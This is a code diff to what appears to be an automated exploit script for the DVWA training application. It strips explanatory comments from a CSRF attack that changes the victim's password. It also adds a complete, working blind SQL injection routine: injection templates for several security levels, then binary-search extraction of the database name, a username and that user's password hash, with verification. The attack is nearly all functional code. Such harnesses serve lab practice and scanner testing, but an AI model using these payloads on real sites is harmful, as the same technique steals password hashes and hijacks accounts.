@@ -303,16 +303,9 @@ def csrf(
     host = urlsplit(url).hostname or "127.0.0.1"
     new_password = "Pwned123" if password != "Pwned123" else "Pwned124"
 
-    if level == "low":
-        # No anti-CSRF token and no origin check: any page can change the password.
-        token = None
-    elif level == "medium":
-        # The Referer must contain SERVER_NAME, which a lure served from the
-        # target's host on another port satisfies.
+    if level == "low" or level == "medium":
         token = None
     elif level == "high":
-        # The token is required and a cross-origin page cannot read it, so it is
-        # harvested with the authenticated session and carried by the lure.
         token = get_csrf_token(s, url, "vulnerabilities/csrf/")
     elif level == "impossible":
         # Not exploitable at this level.
@@ -357,7 +350,6 @@ def csrf(
             page = context.new_page()
             page.goto(lure_url, wait_until="commit", timeout=5000)
 
-            # The lure submits itself; wait for the browser to land on DVWA.
             for _ in range(30):
                 if "/vulnerabilities/csrf/" in page.url:
                     break
@@ -373,7 +365,7 @@ def csrf(
     if "/vulnerabilities/csrf/" not in landed:
         return False
 
-    # Verify: only a real password change lets a fresh session log in.
+    # Verify
     try:
         login(url, username, new_password)
     except RuntimeError:
@@ -383,7 +375,7 @@ def csrf(
     restore = {"password_new": password, "password_conf": password, "Change": "Change"}
     if level == "high":
         token = get_csrf_token(s, url, "vulnerabilities/csrf/")
-        assert token is not None  # optional=False raises instead of returning None
+        assert token is not None
         restore["user_token"] = token
 
     r = s.get(
@@ -483,8 +475,128 @@ def sqli(session, url, level):
     return bool(re.search(r"\b[a-f0-9]{32}\b", r.text))
 
 
-def sqli_blind(session, url, level):
-    return False
+def sqli_blind(session, url, level, username):
+    """Execute blind SQL injection tests against DVWA's SQL Injection (Blind) module."""
+    s = session
+    page = f"{url}/vulnerabilities/sqli_blind/"
+    user_hex = username.encode().hex()
+
+    if level == "low":
+        template = "1' AND ({})#"
+    elif level == "medium":
+        template = "1 AND ({})"
+    elif level == "high":
+        template = "1' AND ({})#"
+    elif level == "impossible":
+        # Not exploitable at this level.
+        #
+        # Why it's safe:
+        #   - Prepared statement: the id is bound to a :id placeholder instead
+        #     of being concatenated into the SQL string.
+        #   - Typed binding: the value is bound as an integer
+        #     (PDO::PARAM_INT / SQLITE3_INTEGER), so injected SQL is data.
+        #   - Input validation: is_numeric() rejects non-numeric input and
+        #     intval() casts the rest to a real integer.
+        #   - Anti-CSRF token: verified on every form submission.
+        #
+        # Reference implementation:
+        # https://github.com/digininja/DVWA/blob/master/vulnerabilities/sqli_blind/source/impossible.php
+        return False
+    else:
+        raise ValueError(f"Unknown level: {level!r}")
+
+    answers = []
+    for condition in ("1=1", "1=2"):
+        payload = template.format(condition)
+        if level == "low":
+            r = s.get(page, params={"id": payload, "Submit": "Submit"})
+        elif level == "medium":
+            r = s.post(page, data={"id": payload, "Submit": "Submit"})
+        elif level == "high":
+            r = s.get(page, cookies={"id": payload})
+        else:
+            raise ValueError(f"Unknown level: {level!r}")
+        answers.append("User ID exists in the database" in r.text)
+    if answers != [True, False]:
+        return False
+
+    if level == "high":
+        # The high level sleeps 2-4 seconds on roughly one in six misses, so
+        # recover only the first four characters of the hash there.
+        password_target = (
+            f"(SUBSTRING((SELECT password FROM users WHERE user = 0x{user_hex}), 1, 4))"
+        )
+    else:
+        password_target = f"(SELECT password FROM users WHERE user = 0x{user_hex})"
+
+    targets = [
+        "DATABASE()",
+        f"(SELECT user FROM users WHERE user = 0x{user_hex})",
+        password_target,
+    ]
+
+    values = []
+    for target in targets:
+        low, high = 0, 64
+        while low < high:
+            middle = (low + high) // 2
+            payload = template.format(f"LENGTH({target}) > {middle}")
+            if level == "low":
+                r = s.get(page, params={"id": payload, "Submit": "Submit"})
+            elif level == "medium":
+                r = s.post(page, data={"id": payload, "Submit": "Submit"})
+            elif level == "high":
+                r = s.get(page, cookies={"id": payload})
+            else:
+                raise ValueError(f"Unknown level: {level!r}")
+            if "User ID exists in the database" in r.text:
+                low = middle + 1
+            else:
+                high = middle
+        length = low
+
+        value = ""
+        for position in range(1, length + 1):
+            low, high = ord(" "), ord("~")
+            while low < high:
+                middle = (low + high) // 2
+                payload = template.format(
+                    f"ASCII(SUBSTRING({target},{position},1)) > {middle}"
+                )
+                if level == "low":
+                    r = s.get(page, params={"id": payload, "Submit": "Submit"})
+                elif level == "medium":
+                    r = s.post(page, data={"id": payload, "Submit": "Submit"})
+                elif level == "high":
+                    r = s.get(page, cookies={"id": payload})
+                else:
+                    raise ValueError(f"Unknown level: {level!r}")
+                if "User ID exists in the database" in r.text:
+                    low = middle + 1
+                else:
+                    high = middle
+            value += chr(low)
+        values.append(value)
+
+    # Verify
+    if values[1] != username:
+        return False
+    for target, value in zip(targets, values):
+        if not value:
+            return False
+        payload = template.format(f"{target} = 0x{value.encode().hex()}")
+        if level == "low":
+            r = s.get(page, params={"id": payload, "Submit": "Submit"})
+        elif level == "medium":
+            r = s.post(page, data={"id": payload, "Submit": "Submit"})
+        elif level == "high":
+            r = s.get(page, cookies={"id": payload})
+        else:
+            raise ValueError(f"Unknown level: {level!r}")
+        if "User ID exists in the database" not in r.text:
+            return False
+
+    return True
 
 
 def weak_session_ids(session, url, level):
@@ -673,7 +785,9 @@ def main():
             "Playwright is not installed; skipping browser-based module(s): "
             + ", ".join(skipped)
         )
-        pretty_print.warn("Install with: pip install playwright && playwright install chromium")
+        pretty_print.warn(
+            "Install with: pip install playwright && playwright install chromium"
+        )
         selected = [name for name in selected if name not in BROWSER_MODULES]
         needs_browser = False
 
@@ -698,6 +812,10 @@ def main():
                         username=args.username,
                         password=args.password,
                         port=args.csrf_port,
+                    )
+                elif name == "sqli_blind":
+                    result = MODULES[name](
+                        session, args.url, args.security, args.username
                     )
                 elif name in BROWSER_MODULES:
                     result = MODULES[name](session, args.url, args.security, browser)
